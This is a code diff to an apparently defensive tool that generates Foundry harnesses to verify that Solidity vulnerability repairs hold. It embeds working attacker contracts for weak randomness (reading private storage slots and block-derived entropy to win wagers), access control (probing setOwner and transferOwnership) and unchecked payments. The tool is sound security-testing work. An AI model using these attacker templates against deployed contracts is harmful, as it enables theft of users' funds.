@@ -56,6 +56,16 @@ def abi_type(type_str: str) -> str:
     return type_str.replace("address payable", "address").strip()
 
 
+def _needs_location(solidity_type: str) -> bool:
+    """Whether a parameter of this type must name a data location.
+
+    Dynamic arrays, `bytes` and `string` are reference types; value types are not, and
+    annotating them is itself an error. `bytes32` is a value type despite the prefix.
+    """
+    t = solidity_type.strip()
+    return t.endswith("[]") or t in ("bytes", "string")
+
+
 @dataclass
 class Entrypoint:
     name: str
@@ -71,7 +81,15 @@ class Entrypoint:
 
     @property
     def decl(self) -> str:
-        return ", ".join(f"{t} {n}" for t, n in self.params)
+        """Parameter list for the generated test function.
+
+        Reference types need an explicit data location: `address[] a2` is a compile
+        error, `address[] memory a2` is not. Omitting it broke every harness for a
+        function taking an array, `bytes` or `string` -- 32 of the 40 compile failures in
+        the adversarial-reach sweep were this one line.
+        """
+        return ", ".join(f"{t}{' memory' if _needs_location(t) else ''} {n}"
+                         for t, n in self.params)
 
     @property
     def call_args(self) -> str:
@@ -104,6 +122,34 @@ def entrypoints(contract) -> list[Entrypoint]:
 _CTOR_DEFAULTS = {
     "address": "address(this)", "bool": "true", "string": '"s"', "bytes": "hex\"\"",
 }
+
+
+def constructor_value_option(contract) -> str:
+    """The `{{value: ...}}` call option, or empty for a non-payable constructor.
+
+    Solidity rejects `new C{value: 0}()` outright when the constructor is not payable,
+    so the option has to be absent rather than zero. Emitting it unconditionally broke
+    every STRICT harness for an ordinary contract -- the Vault benchmark went from
+    JOR 1.0 to 0.0 with no error surfaced, because a harness that fails to compile is
+    reported as "equivalence not established".
+    """
+    return "{{value: 1 ether}}" if _ctor_is_payable(contract) else ""
+
+
+def _ctor_is_payable(contract) -> bool:
+    ctor = contract.constructor if contract is not None else None
+    return bool(ctor is not None and ctor.payable)
+
+
+def constructor_value(contract) -> str:
+    """Ether to send with deployment, as a bare amount (bytecode path).
+
+    A payable constructor usually *demands* it -- SmartBugs'
+    `GuessTheRandomNumberChallenge` does `require(msg.value == 1 ether)` -- so deploying
+    with zero reverts, `setUp` never completes, and the whole harness reports zero tests
+    rather than a failure anyone would notice.
+    """
+    return "1 ether" if _ctor_is_payable(contract) else "0"
 
 
 def default_ctor_args(contract) -> str:
@@ -187,9 +233,9 @@ def creation_bytecode(source: str, contract: str, solc_binary) -> str:
 _DEPLOY_HELPER = """
     /// Deploy from raw creation bytecode, so the harness never needs the contract's
     /// Solidity type and is therefore not bound to its compiler version.
-    function _deploy(bytes memory code) internal returns (address addr) {
+    function _deploy(bytes memory code, uint256 value) internal returns (address addr) {
         assembly {
-            addr := create(0, add(code, 0x20), mload(code))
+            addr := create(value, add(code, 0x20), mload(code))
         }
         require(addr != address(0), "deploy failed");
     }
@@ -216,8 +262,9 @@ contract {name} is Test {{
     bytes internal constant PATCHED_CODE = hex"{patched_code}";
 
     function setUp() public {{
-        a = _deploy(ORIG_CODE);
-        b = _deploy(PATCHED_CODE);
+        vm.deal(address(this), 1000 ether);
+        a = _deploy(ORIG_CODE, {ctor_value});
+        b = _deploy(PATCHED_CODE, {ctor_value});
         vm.deal(BENIGN, 100 ether);
 {seed_calls}    }}
 
@@ -240,8 +287,9 @@ contract {name} is Test {{
     bytes internal constant PATCHED_CODE = hex"{patched_code}";
 
     function setUp() public {{
-        a = _deploy(ORIG_CODE);
-        b = _deploy(PATCHED_CODE);
+        vm.deal(address(this), 1000 ether);
+        a = _deploy(ORIG_CODE, {ctor_value});
+        b = _deploy(PATCHED_CODE, {ctor_value});
         atkA = new Attacker();
         atkB = new Attacker();
         vm.deal(BENIGN, 100 ether);
@@ -316,8 +364,9 @@ contract {name} is Test {{
     address internal constant BENIGN = address(0xB0B);
 
     function setUp() public {{
-        a = new Orig({ctor_args});
-        b = new Patched({ctor_args});
+        vm.deal(address(this), 1000 ether);
+        a = new Orig{ctor_value_opt}({ctor_args});
+        b = new Patched{ctor_value_opt}({ctor_args});
         vm.deal(BENIGN, 100 ether);
         // STRICT harnesses seed for the same reason CONDITIONAL ones do, and the
         // omission here was worse than a missing feature: on a contract whose
@@ -349,8 +398,9 @@ contract {name} is Test {{
     address internal constant BENIGN = address(0xB0B);
 
     function setUp() public {{
-        a = new Orig({ctor_args});
-        b = new Patched({ctor_args});
+        vm.deal(address(this), 1000 ether);
+        a = new Orig{ctor_value_opt}({ctor_args});
+        b = new Patched{ctor_value_opt}({ctor_args});
         // One attacker per target: `attack` records state, and sharing an instance
         // across both contracts would let the first run's residue decide the second.
         atkA = new Attacker();
@@ -391,12 +441,34 @@ _DIFF_TEST = """    function testDiff_{fn}({decl}) public {{
 
 _ADV_TEST = """    /// The original must fall to the exploit; the patched must survive it.
     /// Derived from Slither finding: {detector} on {target}
+    ///
+    /// Actors receive the target's first storage words. `private` is a compile-time
+    /// visibility, not confidentiality: every slot is readable on chain, which is
+    /// exactly what makes a stored "random" answer guessable. Actors that do not need
+    /// them ignore the argument.
     function testAdv_{fn}() public {{
-        bool exploitedOriginal = atkA.attack(address(a));
+        bool exploitedOriginal = atkA.attack(address(a), _readSlots(address(a)));
         assertTrue(exploitedOriginal, "original was not exploitable: repair is vacuous");
 
-        bool exploitedPatched = atkB.attack(address(b));
+        bool exploitedPatched = atkB.attack(address(b), _readSlots(address(b)));
         assertFalse(exploitedPatched, "patched contract remains exploitable");
+    }}
+
+"""
+
+_SLOTS_HELPER = """
+    /// The target's first storage words, handed to every adversarial actor.
+    ///
+    /// Defined once here rather than inside the adversarial test: that template renders
+    /// once per Slither finding, so a contract with three findings emitted three copies
+    /// of this function and the harness failed to compile with "function with same name
+    /// and parameter types defined twice". Every single-finding contract compiled, which
+    /// is why it survived the fixtures and only broke on real code.
+    function _readSlots(address who) internal view returns (uint256[] memory out) {{
+        out = new uint256[]({n_hint_slots});
+        for (uint256 i = 0; i < {n_hint_slots}; ++i) {{
+            out[i] = uint256(vm.load(who, bytes32(i)));
+        }}
     }}
 """
 
@@ -470,8 +542,15 @@ def external_addresses(source: str) -> list[str]:
 
 
 def render_etch_calls(source: str) -> str:
+    """Etch permissive code at each hardcoded dependency address.
+
+    Addresses go in as a `bytes20` hex literal rather than an address literal. Solidity
+    rejects a 40-hex-digit literal that is not EIP-55 checksummed, and the addresses
+    found in real source frequently are not -- so copying them through verbatim turns a
+    dependency stub into a compile error. A hex string literal carries no checksum rule.
+    """
     return "".join(
-        f'        vm.etch({addr}, hex"{_PERMISSIVE_STUB}");\n'
+        f'        vm.etch(address(bytes20(hex"{addr[2:]}")), hex"{_PERMISSIVE_STUB}");\n'
         for addr in external_addresses(source)
     )
 
@@ -510,7 +589,8 @@ def generate(name: str, mode: EquivalenceMode, orig: str, patched: str,
              functions: list[Entrypoint] | list[dict],
              findings: list[dict] | None = None, pragma: str = "^0.8.20",
              ctor_args: str = "", n_slots: int = 16,
-             etch_source: str = "") -> str:
+             etch_source: str = "", ctor_value: str = "0",
+             ctor_value_opt: str = "") -> str:
     """Render a differential harness.
 
     `functions` accepts `Entrypoint`s or the legacy dict form
@@ -527,6 +607,7 @@ def generate(name: str, mode: EquivalenceMode, orig: str, patched: str,
 
     common = dict(pragma=pragma, orig=orig, patched=patched, orig_path=orig_path,
                   patched_path=patched_path, name=name, ctor_args=ctor_args,
+                  ctor_value=ctor_value, ctor_value_opt=ctor_value_opt,
                   diff_tests=render_diff_tests(eps),
                   storage_helper=_LOG_HELPER + _STORAGE_HELPER.format(n_slots=n_slots))
 
@@ -538,9 +619,11 @@ def generate(name: str, mode: EquivalenceMode, orig: str, patched: str,
         # says nothing about it.
         return _STRICT_TEMPLATE.format(**common, check_tests=render_check_tests(eps))
 
+    # CONDITIONAL only: a STRICT harness has no adversarial actor to hand slots to.
+    common["storage_helper"] += _SLOTS_HELPER.format(n_hint_slots=n_slots)
     adv = "\n".join(
         _ADV_TEST.format(fn=f.get("fn", f"case{i}"), detector=f.get("detector", "?"),
-                         target=f.get("target", "?"))
+                         target=f.get("target", "?"), n_hint_slots=n_slots)
         for i, f in enumerate(findings or [])
     )
     return _CONDITIONAL_TEMPLATE.format(**common, adv_tests=adv)
@@ -571,7 +654,7 @@ contract Attacker {
     /// the correct repair for "remaining exploitable".
     ///
     /// A profit test needs no per-contract knowledge and works on any version.
-    function attack(address t) external payable returns (bool) {
+    function attack(address t, uint256[] memory) external payable returns (bool) {
         target = t;
         depth = 0;
         uint256 before = address(this).balance;
@@ -599,7 +682,7 @@ ACCESS_CONTROL_ATTACKER = _ATTACKER_HEADER + """
 contract Attacker {
     /// Succeeds iff an unauthorised caller can mutate privileged state. The attacker is
     /// never granted a role, so any accepted call is by definition unprotected.
-    function attack(address t) external payable returns (bool) {
+    function attack(address t, uint256[] memory) external payable returns (bool) {
         string[4] memory probes = [
             "initialize(address)", "setOwner(address)",
             "transferOwnership(address)", "grantRole(bytes32,address)"
@@ -624,7 +707,7 @@ contract Attacker {
     /// send will proceed as though payment succeeded; one that checks will revert.
     bool internal reject = true;
 
-    function attack(address t) external payable returns (bool) {
+    function attack(address t, uint256[] memory) external payable returns (bool) {
         (bool ok, ) = t.call{value: 1 ether}(abi.encodeWithSignature("deposit()"));
         if (!ok) return false;
         (bool sent, ) = t.call(abi.encodeWithSignature("withdraw()"));
@@ -640,18 +723,62 @@ contract Attacker {
 
 WEAK_RANDOMNESS_ATTACKER = _ATTACKER_HEADER + """
 contract Attacker {
-    /// Succeeds iff the outcome is predictable from block state the caller can observe
-    /// in the same transaction -- which is exactly what block.timestamp entropy means.
-    function attack(address t) external payable returns (bool) {
-        (bool ok, bytes memory ret) = t.call(abi.encodeWithSignature("draw()"));
-        if (!ok || ret.length < 32) return false;
-        uint256 observed = abi.decode(ret, (uint256));
-        uint256 predicted = uint256(
-            keccak256(abi.encodePacked(block.timestamp, block.prevrandao))
-        );
-        return observed == predicted;
+    /// Weak randomness is exploitable because the "secret" is not secret.
+    ///
+    /// The previous version called a hardcoded `draw()` and compared its return value
+    /// against one guessed entropy formula. Nothing in the corpus is shaped like that:
+    /// these contracts store the answer and expose a payable guess, and they do not
+    /// return the outcome at all. It fired on nothing.
+    ///
+    /// Two things a caller can actually do, and neither needs the contract's formula:
+    ///
+    ///   1. Read the answer. `private` is compile-time visibility, not confidentiality
+    ///      -- every storage slot is public on chain. The harness passes the target's
+    ///      first slots in as `hints`.
+    ///   2. Recompute it. Entropy drawn from block state is available to the caller in
+    ///      the same transaction, so the usual derivations are tried as well.
+    ///
+    /// Success stays economic: the attacker exploited the contract iff it ends up
+    /// holding more than it staked.
+    /// Profit is measured **per guess**, not across the sweep. Summing over the whole
+    /// campaign looks equivalent and is not: the actor tries every readable slot, so a
+    /// correct guess winning 2 ether is buried under nineteen wrong ones costing 1 ether
+    /// each, and a successful exploit reports a net loss. One guess that returns more
+    /// than it staked is the exploit; the rest are the cost of not knowing which.
+    function attack(address t, uint256[] memory hints) external payable returns (bool) {
+        bool won = false;
+        for (uint256 i = 0; i < hints.length; ++i) {
+            won = _guess(t, hints[i]) || won;
+        }
+        uint256[] memory guesses = _predictions();
+        for (uint256 i = 0; i < guesses.length; ++i) {
+            won = _guess(t, guesses[i]) || won;
+        }
+        return won;
     }
 
+    /// Caller-observable derivations these contracts habitually use as entropy.
+    function _predictions() internal view returns (uint256[] memory out) {
+        out = new uint256[](4);
+        out[0] = uint256(keccak256(abi.encodePacked(blockhash(block.number - 1),
+                                                    block.timestamp)));
+        out[1] = uint256(keccak256(abi.encodePacked(block.timestamp)));
+        out[2] = uint256(blockhash(block.number - 1));
+        out[3] = block.timestamp;
+    }
+
+    function _guess(address t, uint256 value) internal returns (bool) {
+        // The stake is whatever the contract demands; 1 ether covers this corpus, and a
+        // rejected guess simply reverts and costs the attempt nothing.
+        uint256 before = address(this).balance;
+        (bool ok, ) = t.call{value: __STAKE__}(
+            abi.encodeWithSignature(__GUESS_SIG__, value));
+        ok;
+        return address(this).balance > before;
+    }
+
+    /// Deliberately trivial: prizes here arrive via `transfer`, which forwards 2300 gas.
+    /// Anything more here would revert the payout and hide a successful exploit.
     receive() external payable {}
 }
 """
@@ -682,7 +809,8 @@ ATTACKER_STUB = REENTRANCY_ATTACKER          # backwards-compatible alias
 
 def select_attacker(findings: list[dict] | None,
                     fund_sig: str = "deposit()", drain_sig: str = "withdraw()",
-                    fund_call: str = "", drain_call: str = "") -> str:
+                    fund_call: str = "", drain_call: str = "",
+                    guess_sig: str = "guess(uint256)", stake: str = "1 ether") -> str:
     """Choose the adversarial actor, bound to this contract's actual entrypoints.
 
     The signatures used to be literal `deposit()` / `withdraw()`. That works on a fixture
@@ -706,7 +834,9 @@ def select_attacker(findings: list[dict] | None,
     return (src.replace("__FUND_CALL__", fund_call)
                .replace("__DRAIN_CALL__", drain_call)
                .replace("__FUND_SIG__", fund_sig)
-               .replace("__DRAIN_SIG__", drain_sig))
+               .replace("__DRAIN_SIG__", drain_sig)
+               .replace("__GUESS_SIG__", f'"{guess_sig}"')
+               .replace("__STAKE__", stake))
 
 
 # How an adversarial actor fills a parameter it was not given a value for. An attacker
@@ -744,6 +874,19 @@ def attacker_payload(ep: Entrypoint | None, fallback_sig: str,
         return f'abi.encodeWithSignature("{fallback_sig}")'
     args = "".join(f", {_actor_arg(t, amount_expr)}" for t, _ in ep.params)
     return f'abi.encodeWithSignature("{ep.sig}"{args})'
+
+
+def discover_guess(eps: list[Entrypoint]) -> Entrypoint | None:
+    """A payable entrypoint taking a single numeric argument -- the shape of a wager.
+
+    `guess(uint8)`, `play(uint256)`, `bet(uint256)`: the caller stakes value and names a
+    number. Keying on the name instead would miss most of them.
+    """
+    for e in eps:
+        if (e.is_payable and len(e.params) == 1
+                and e.params[0][0].startswith(("uint", "int"))):
+            return e
+    return None
 
 
 def discover_actors(eps: list[Entrypoint],
@@ -827,6 +970,8 @@ def synthesise(out_dir: Path | str, contract: str, mode: EquivalenceMode,
         orig_path=f"./orig/{contract}.sol", patched_path=f"./patched/{contract}.sol",
         functions=eps, findings=findings, pragma=pragma, ctor_args=ctor_args,
         n_slots=n_slots, etch_source=original_source,
+        ctor_value=constructor_value(slither_contract),
+        ctor_value_opt=constructor_value_option(slither_contract),
     )
     if needs_bytecode_deployment(original_source):
         from ..kg.corpus import solc_for_pragma
@@ -840,6 +985,7 @@ def synthesise(out_dir: Path | str, contract: str, mode: EquivalenceMode,
                     else _BYTECODE_CONDITIONAL)
         body = dict(
             pragma="^0.8.20", name=f"SolSmith{contract}Diff",
+            ctor_value=constructor_value(slither_contract),
             orig_code=creation_bytecode(original_source, contract, solc_bin),
             patched_code=creation_bytecode(patched_source, contract, solc_bin),
             diff_tests=render_diff_tests(eps),
@@ -848,11 +994,12 @@ def synthesise(out_dir: Path | str, contract: str, mode: EquivalenceMode,
             storage_helper=_LOG_HELPER + _STORAGE_HELPER.format(n_slots=n_slots),
         )
         if mode is not EquivalenceMode.STRICT:
+            body["storage_helper"] += _SLOTS_HELPER.format(n_hint_slots=n_slots)
             fund_ep, drain_ep = discover_actors(eps, drain_hint)
             body["adv_tests"] = "\n".join(
                 _ADV_TEST.format(fn=f.get("fn", f"case{i}"),
                                  detector=f.get("detector", "?"),
-                                 target=f.get("target", "?"))
+                                 target=f.get("target", "?"), n_hint_slots=n_slots)
                 for i, f in enumerate(findings or []))
             source = template.format(**body)
             return write_harness(
@@ -860,7 +1007,8 @@ def synthesise(out_dir: Path | str, contract: str, mode: EquivalenceMode,
                 attacker_source=select_attacker(
                     findings,
                     fund_call=attacker_payload(fund_ep, "deposit()"),
-                    drain_call=attacker_payload(drain_ep, "withdraw()")))
+                    drain_call=attacker_payload(drain_ep, "withdraw()"),
+                    guess_sig=(g.sig if (g := discover_guess(eps)) else "guess(uint256)")))
         return write_harness(out_dir, f"SolSmith{contract}Diff", template.format(**body))
 
     fund_ep, drain_ep = discover_actors(eps, drain_hint)
@@ -870,7 +1018,8 @@ def synthesise(out_dir: Path | str, contract: str, mode: EquivalenceMode,
         attacker_source=select_attacker(
             findings,
             fund_call=attacker_payload(fund_ep, "deposit()"),
-            drain_call=attacker_payload(drain_ep, "withdraw()")),
+            drain_call=attacker_payload(drain_ep, "withdraw()"),
+            guess_sig=(g.sig if (g := discover_guess(eps)) else "guess(uint256)")),
     )
 
 
